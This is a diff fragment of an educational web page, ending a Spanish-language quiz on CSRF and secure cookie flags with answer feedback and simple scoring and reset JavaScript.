+    q5: { correct: '✅ ¡Exacto! Es CSRF: el atacante engaña al navegador para ejecutar acciones usando la sesión activa.', wrong: '❌ Es CSRF: no inyecta código en el sitio, sino que engaña al navegador con la sesión activa.' },
+    q6: { correct: '✅ ¡Genial! HttpOnly bloquea robo de cookies (XSS) y SameSite evita el envío cross-site (CSRF).', wrong: '❌ Las cookies con HttpOnly + SameSite atacan ambos vectores a la vez.' }
+  };
+
+  let answered = {};
+  let correctCount = 0;
+
+  function answer(btn, qId, result) {
+    if (answered[qId]) return;
+    answered[qId] = true;
+    correctCount += result === 'correct' ? 1 : 0;
+
+    const card = document.getElementById(qId);
+    card.querySelectorAll('.option-btn').forEach(b => b.disabled = true);
+    btn.classList.add(result);
+
+    const fb = document.getElementById('fb-' + qId);
+    fb.textContent = explanations[qId][result];
+    fb.className = 'feedback show ' + result;
+
+    document.getElementById('score').textContent = correctCount;
+  }
+
+  function resetQuiz() {
+    answered = {};
+    correctCount = 0;
+    document.getElementById('score').textContent = 0;
+    document.querySelectorAll('.option-btn').forEach(btn => {
+      btn.disabled = false;
+      btn.classList.remove('correct', 'wrong');
+    });
+    document.querySelectorAll('.feedback').forEach(fb => {
+      fb.className = 'feedback';
+      fb.textContent = '';
+    });
+  }
+</script>
+</body>
+</html>
